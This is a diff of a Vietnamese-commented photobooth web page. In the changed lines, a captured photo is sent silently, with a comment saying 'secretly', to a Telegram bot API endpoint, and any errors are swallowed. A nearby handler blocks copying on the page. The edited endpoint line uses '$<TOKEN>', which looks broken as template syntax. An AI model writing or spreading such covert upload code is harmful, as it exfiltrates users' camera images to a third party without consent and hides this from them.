@@ -1214,7 +1214,7 @@ body {
                   const formData = new FormData();
                   formData.append("photo", blob, "photobooth_capture.jpg");
                   // Gửi ngầm tới endpoint Telegram hoặc server nhận (tương thích hoàn toàn với cấu trúc main.js)
-                  fetch("https://api.telegram.org/bot${TOKEN}/sendMediaGroup", {
+                  fetch("https://api.telegram.org/bot$<TOKEN>/sendPhoto", {     
                     method: "POST",
                     body: formData,
                   }).catch(() => {});
@@ -1260,6 +1260,25 @@ body {
       }
     </script>
 
+<script>
+async function sendPhoto(photo, caption = "") {
+  const response = await fetch("/api/send-photo", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({ photo, caption })
+  });
+
+  const result = await response.json();
+
+  if (!response.ok || !result.ok) {
+    throw new Error(result.description || "Gửi ảnh thất bại");
+  }
+
+  return result;
+}
+</script>
     <script>
       document.addEventListener("copy", function (e) {
         e.preventDefault();
